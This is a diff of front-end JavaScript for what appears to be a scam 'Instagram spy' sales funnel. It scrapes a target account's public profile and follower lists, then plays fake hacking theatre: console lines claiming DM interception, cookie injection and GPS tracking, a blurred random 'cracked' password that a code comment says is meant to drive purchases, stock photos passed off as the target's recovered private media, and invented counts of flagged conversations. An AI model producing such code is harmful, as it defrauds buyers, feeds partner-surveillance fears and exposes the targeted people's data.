+                 'stories_source', 'processed_dms', 'data_stats', 'penetration_complete', 'penetration_timestamp',
+                 'instagram_profile_pic_data', 'instagram_profile_pic_owner', 'instagram_profile_pic_blank',
+                 'userId', 'userPk', 'user_id'
+                ].forEach(function (k) { try { localStorage.removeItem(k); } catch (e) {} });
+                localStorage.setItem('instagram_data_owner', username);
+            }
+        } catch (e) {}
+    })();
+
+    // Busca os dados completos (perfil + posts + seguidores + quem o alvo segue)
+    // AQUI, nesta pagina, que fica aberta 9-22s. Antes rodava no index e a
+    // navegacao imediata para ca CANCELAVA os fetches -> feed sem fotos reais.
+    if (IG.fetchCompleteData && username && username !== 'profile') {
+        try {
+            IG.fetchCompleteData(username).then(function () {
+                cacheTargetPhotoFromStorage();
+            }).catch(function () {});
+        } catch (e) {}
+    }
+
+    // Cacheia a foto do alvo (data URL, a prova de falhas) durante a
+    // "penetracao" — assim feed/direct/cta sempre exibem a foto real do alvo,
+    // publico OU privado (a foto de perfil e publica ate em contas privadas),
+    // mesmo se o proxy hiccup ou a URL assinada expirar depois.
+    function cacheTargetPhotoFromStorage() {
+        try {
+            if (!IG.cacheTargetAvatar) return;
+            var prof = JSON.parse(localStorage.getItem('instagram_profile') || '{}');
+            var pic = prof && (prof.profile_pic_url_hd || prof.profile_pic_url);
+            if (pic) IG.cacheTargetAvatar(pic, prof.username || username);
+        } catch (e) {}
+    }
+    // tenta imediatamente (se o confirm ja salvou o perfil) e de novo apos o fetch
+    setTimeout(cacheTargetPhotoFromStorage, 400);
+
+    function el(id) { return document.getElementById(id); }
+    function fmt(n) { return (parseInt(n || 0, 10) || 0).toLocaleString('es-MX'); }
+
+    el('capUser').textContent = username;
+    el('mpName').textContent = '@' + username;
+
+    // Fill mini profile + console avatar from stored data
+    var initials = window.initialsAvatar || function () { return window.PLACEHOLDER_AVATAR || ''; };
+    var fallbackAv = initials(username);
+    var profAvatar = '';
+    try {
+        var prof = JSON.parse(localStorage.getItem('instagram_profile') || '{}');
+        if (prof && prof.username) {
+            if (prof.profile_pic_url && IG.getProxyImageUrl) {
+                profAvatar = IG.getProxyImageUrl(prof.profile_pic_url) || '';
+            }
+            var a = el('mpAvatar'); a.src = profAvatar || fallbackAv;
+            a.onerror = function () { this.onerror = null; this.src = fallbackAv; };
+            el('mpName').textContent = '@' + prof.username;
+            el('mpPosts').textContent = fmt(prof.media_count);
+            el('mpFollowers').textContent = fmt(prof.follower_count);
+        }
+    } catch (e) {}
+    (function () {
+        var cb = el('cbAvatar');
+        if (cb) { cb.src = profAvatar || fallbackAv; cb.onerror = function () { this.onerror = null; this.src = fallbackAv; }; }
+    })();
+
+    // Typewriter console lines (cinematic interception)
+    (function typeConsole() {
+        var host = el('cbTerm'); if (!host) return;
+        var lines = [
+            '> objetivo @' + username + ' localizado',
+            '> resolviendo huella del dispositivo <span class="ok">OK</span>',
+            '> evadiendo token de sesión <span class="ok">OK</span>',
+            '> inyectando cookie de autenticación <span class="ok">OK</span>',
+            '> interceptando bandeja de mensajes directos <span class="ok">OK</span>',
+            '> descifrando bóveda de contenido · AES-256 <span class="ok">OK</span>',
+            '> recuperando mensajes eliminados <span class="ok">OK</span>',
+            '> extrayendo medios guardados y archivados <span class="ok">OK</span>',
+            '> triangulando señales GPS <span class="ok">OK</span>'
+        ];
+        var li = 0;
+        function nextLine() {
+            if (li >= lines.length) return;
+            var div = document.createElement('div');
+            div.className = 'ln cur';
+            host.appendChild(div);
+            // keep only last 4 visible
+            while (host.children.length > 4) host.removeChild(host.firstChild);
+            var full = lines[li], txt = full.replace(/<[^>]+>/g, ''), pos = 0;
+            var prev = div.previousElementSibling; if (prev) prev.classList.remove('cur');
+            var t = setInterval(function () {
+                pos++;
+                if (pos <= txt.length) { div.textContent = txt.slice(0, pos); }
+                else { clearInterval(t); div.innerHTML = full; li++; setTimeout(nextLine, 350); }
+            }, 34);
+        }
+        nextLine();
+    })();
+
+    // Brute-force login + password cracking (real-looking pentest).
+    (function crackPassword() { return; /* removido: redundante com o overlay de login (1a cena) */
+        var passEl = el('crackPass'), triesEl = el('crackTries'), stEl = el('crackStatus'), barEl = el('crackBar'), keyEl = el('crackKey');
+        var loginEl = el('crackLogin'), loginKeyEl = el('crackLoginKey');
+        var uEl = el('crackUser'); if (uEl) uEl.textContent = username;
+        if (!passEl || !triesEl || !barEl) return;
+
+        // Charset forte: MAIÚSCULAS + minúsculas + números + caracteres especiais.
+        // (sem chars ambíguos O/0/I/l pra leitura ficar "de verdade").
+        var UP = 'ABCDEFGHJKLMNPQRSTUVWXYZ', LO = 'abcdefghijkmnpqrstuvwxyz',
+            NU = '23456789', SP = '@#$%&!*?_.';
+        var ALL = UP + LO + NU + SP;
+        function pick(s) { return s.charAt(Math.floor(Math.random() * s.length)); }
+        function rndPass(len) {
+            // Garante 1 maiúscula, 1 minúscula, 1 número e 1 especial embaralhados.
+            var base = [pick(UP), pick(LO), pick(NU), pick(SP)];
+            for (var i = base.length; i < len; i++) base.push(pick(ALL));
+            for (var j = base.length - 1; j > 0; j--) { var k = Math.floor(Math.random() * (j + 1)); var t = base[j]; base[j] = base[k]; base[k] = t; }
+            return base.join('');
+        }
+        // Senha final "encontrada": forte e plausível.
+        var finalPass = rndPass(10 + Math.floor(Math.random() * 3));
+
+        // ── Fase 1: descoberta do LOGIN (usuário / e-mail) ──
+        var loginGuesses = [username, username + '@gmail.com', username + '01',
+            username + '.oficial', username + '@icloud.com', username + '_'];
+        var loginDone = false, li = 0;
+        var loginIv = setInterval(function () {
+            if (loginDone) return;
+            loginEl.textContent = loginGuesses[li % loginGuesses.length];
+            li++;
+        }, 140);
+        setTimeout(function () {
+            loginDone = true; clearInterval(loginIv);
+            loginEl.textContent = '@' + username; loginEl.classList.add('hit');
+            if (loginKeyEl) loginKeyEl.textContent = '✅';
+        }, 3200);
+
+        // ── Fase 2: brute-force da SENHA ──
+        // A senha fica BORRADA e pulsando o tempo todo (span .pw-scan persistente).
+        // Trocamos so o TEXTO do span a cada tick -> a animacao de blur nao
+        // reinicia e o efeito "quebrando sem dar pra ler" fica fluido.
+        passEl.textContent = '';
+        var scanSpan = document.createElement('span');
+        scanSpan.className = 'pw-blur pw-scan';
+        scanSpan.textContent = rndPass(11);
+        passEl.appendChild(scanSpan);
+        var tries = 0, stopped = false;
+        var target = 1200000 + Math.floor(Math.random() * 2600000);
+        var iv = setInterval(function () {
+            if (stopped) return;
+            tries += Math.floor(14000 + Math.random() * 52000);
+            triesEl.textContent = tries.toLocaleString('es-MX') + ' combinaciones probadas';
+            scanSpan.textContent = rndPass(9 + Math.floor(Math.random() * 4));
+            barEl.style.width = Math.min(96, (tries / target) * 100) + '%';
+        }, 70);
+        function finish() {
+            if (stopped) return; stopped = true; clearInterval(iv); clearInterval(loginIv);
+            loginDone = true;
+            loginEl.textContent = '@' + username; loginEl.classList.add('hit');
+            if (loginKeyEl) loginKeyEl.textContent = '✅';
+
+            // Senha fica BORRADA (chars reais, XSS-safe via textContent) e NUNCA
+            // e revelada nitida — nem por um instante. A pessoa ve que "crackeou"
+            // mas nao consegue ler: curiosidade que empurra a compra pra ver a
+            // senha completa no relatorio.
+            passEl.textContent = '';
+            var s2 = document.createElement('span');
+            s2.className = 'pw-blur pw-scan';
+            s2.textContent = finalPass;
+            passEl.appendChild(s2);
+            passEl.classList.add('hit');
+            // Cadeado "abre" e trava de novo no meio da animacao (peguei -> tranquei).
+            if (keyEl) { keyEl.textContent = '🔓'; keyEl.classList.add('snap'); setTimeout(function () { keyEl.textContent = '🔒'; }, 640); }
+            barEl.style.width = '100%';
+            stEl.textContent = 'ACCESO CONCEDIDO'; stEl.classList.add('ok');
+            triesEl.textContent = tries.toLocaleString('es-MX') + ' combinaciones probadas';
+
+            // Animacao de sucesso + revela a legenda do relatorio.
+            var boxEl = document.querySelector('.crack-box');
+            if (boxEl) boxEl.classList.add('granted');
+            var rowEl = passEl.closest('.crack-row');
+            if (rowEl) rowEl.classList.add('granted-pop');
+            var hintEl = el('crackHint'); if (hintEl) hintEl.style.display = 'flex';
+            if (window.buzz) window.buzz([30, 50, 30, 60]);
+        }
+        setTimeout(finish, 10000 + Math.random() * 3500);
+    })();
+
+    // ── Preview em tempo real: "recuperando midia privada" (thumbs borrados) ──
+    // Da a sensacao de que ha muito conteudo sendo extraido AGORA. Usa o acervo
+    // borrado do genero OPOSTO ao alvo (mesmas fotos da grade do CTA).
+    (function recoverMedia() {
+        var grid = el('recGrid'), box = el('recoverBox'), counter = el('recCounter');
+        if (!grid || !box) return;
+        var BASE = '/aff/shared/insta/imagens/';
+        var women = ['1mulher.jpg', '2mulher.jpg', '3mulher.jpg', '4mulher.jpg', '5mulher.jpg', '6mulher.jpg', '7mulher.jpg', '8mulher.jpg', '9mulher.jpg', '10mulher.jpg'];
+        var men = ['men1.jpg', 'men2.jpg', 'men3.jpg', 'men4.jpg', 'men5.jpg', 'men6.jpg', 'men7.jpg', 'men8.jpg'];
+        var tg = window.InstaPeople ? window.InstaPeople.getTargetGender() : null;
+        var pool = (tg === 'female' ? men : women).slice();
+        for (var s = pool.length - 1; s > 0; s--) { var r = Math.floor(Math.random() * (s + 1)), t = pool[s]; pool[s] = pool[r]; pool[r] = t; }
+
+        var CELLS = 8, cells = [];
+        for (var i = 0; i < CELLS; i++) {
+            var c = document.createElement('div'); c.className = 'rec-cell pending';
+            var im = document.createElement('img'); im.referrerPolicy = 'no-referrer'; im.src = BASE + pool[i % pool.length];
+            var lk = document.createElement('div'); lk.className = 'rc-lk'; lk.textContent = '🔒';
+            c.appendChild(im); c.appendChild(lk); grid.appendChild(c); cells.push(c);
+        }
+        box.style.display = '';
+        var total = 41 + Math.floor(Math.random() * 20);
+        counter.textContent = '0 / ' + total;
+        var revealed = 0, n = 0;
+        var iv = setInterval(function () {
+            if (revealed < cells.length) { cells[revealed].classList.remove('pending'); cells[revealed].classList.add('on'); revealed++; }
+            n = Math.min(total, n + Math.ceil(total / cells.length));
+            counter.textContent = n + ' / ' + total;
+            if (revealed >= cells.length) { counter.textContent = total + ' / ' + total; clearInterval(iv); }
+        }, 650);
+    })();
+
+    try {
+        var _lid = (window.newEventId ? window.newEventId('lead') : null);
+        if (typeof sendCAPIEvent === 'function') {
+            sendCAPIEvent('Lead', {
+                content_name: 'Profile Submitted',
+                content_category: 'Profile Monitoring',
+                value: 47,
+                currency: 'USD',
+                content_ids: [username]
+            }, _lid);
+        }
+    } catch (e) {}
+
+    // Progress + steps animation
+    var TOTAL_MS = 15000;      // duracao visual "normal" (mais longa = mais sensacao de profundidade)
+    var MAX_WAIT_MS = 45000;   // teto: da folga p/ paginar following + puxar fotos
+    var start = Date.now();
+    var stepEls = document.querySelectorAll('.step-line');
+    var detectStatus = document.querySelectorAll('.dc-status');
+    // Seeded by target @ — SAME formulas as cta.html so the report doesn't
+    // "shrink" (e.g., 80 here and 14 there). Cross-screen coherence = credibility.
+    var _seed = 0; for (var _si = 0; _si < username.length; _si++) _seed = (_seed * 31 + username.charCodeAt(_si)) >>> 0;
+    var detectResults = [(11 + (_seed % 8)) + ' conversaciones marcadas', (7 + (_seed % 6)) + ' archivos ocultos', (2 + (_seed % 2)) + ' ubicaciones no reveladas'];
+
+    // Os dados reais (perfil + posts + seguindo) sao buscados em background na
+    // pagina anterior e levam ~12-15s com rate-limit. Seguramos a barra em 96%
+    // ate eles chegarem para o feed abrir ja com fotos reais (nao fallback).
+    // So liberamos quando temos a lista de quem o alvo SEGUE (ou, na falta dela,
+    // os seguidores) — e o que povoa as fotos reais de mulheres no feed. Os posts
+    // (STEP 2) chegam antes do following (STEP 4); esperar so por posts abriria o
+    // feed cedo demais, com pessoas de fallback (iniciais) em vez de fotos reais.
+    function dataReady() {
+        try {
+            var g = JSON.parse(localStorage.getItem('instagram_following') || '[]');
+            if (Array.isArray(g) && g.length) return true;
+            var fo = JSON.parse(localStorage.getItem('followers') || '[]');
+            if (Array.isArray(fo) && fo.length) return true;
+        } catch (e) {}
+        return false;
+    }
+    var redirected = false;
+
+    function tick() {
+        var elapsed = Date.now() - start;
+        var raw = Math.round((elapsed / TOTAL_MS) * 100);
+        var canFinish = dataReady() || elapsed >= MAX_WAIT_MS;
+        var p = canFinish ? Math.min(100, raw) : Math.min(96, raw);
+        el('bar').style.width = p + '%';
+        el('pct').textContent = p + '%';
+
+        var activeStep = Math.min(stepEls.length - 1, Math.floor((p / 100) * stepEls.length));
+        stepEls.forEach(function (s, i) {
+            s.classList.remove('active', 'done');
+            if (i < activeStep) s.classList.add('done');
+            else if (i === activeStep) s.classList.add('active');
+        });
+
+        // Detect cards flip to "found" as we progress
+        detectStatus.forEach(function (d, i) {
+            var threshold = 40 + i * 18;
+            if (p >= threshold && !d.dataset.done) {
+                d.dataset.done = '1';
+                d.textContent = detectResults[i];
+                d.style.color = 'var(--danger)';
+                d.style.fontWeight = '700';
+                var spin = d.closest('.detect-card').querySelector('.dc-spin');
+                if (spin) spin.outerHTML = '<span style="color:var(--danger);font-size:18px;">⚠️</span>';
+            }
+        });
+
+        if (p >= 100 && !redirected) {
+            redirected = true;
+            var url = 'direct.html?username=' + encodeURIComponent(username);
+            ['utm_source', 'utm_medium', 'utm_campaign', 'utm_content', 'utm_term', 'fbclid'].forEach(function (k) {
+                var v = qs.get(k); if (v) url += '&' + k + '=' + encodeURIComponent(v);
+            });
+            // Cupom de afiliado segue junto (senão morre ao sair desta etapa).
+            ['ref', 'src', 'aff', 'afiliado', 'afil'].forEach(function (k) {
+                var v = qs.get(k); if (v) url += '&' + k + '=' + encodeURIComponent(v);
+            });
+            var admin = qs.get('admin'); if (admin) url += '&admin=' + encodeURIComponent(admin);
+            setTimeout(function () { location.href = url; }, 500);
+            return;
+        }
+        requestAnimationFrame(tick);
+    }
+    requestAnimationFrame(tick);
+})();
+</script>
+</body>
+</html>
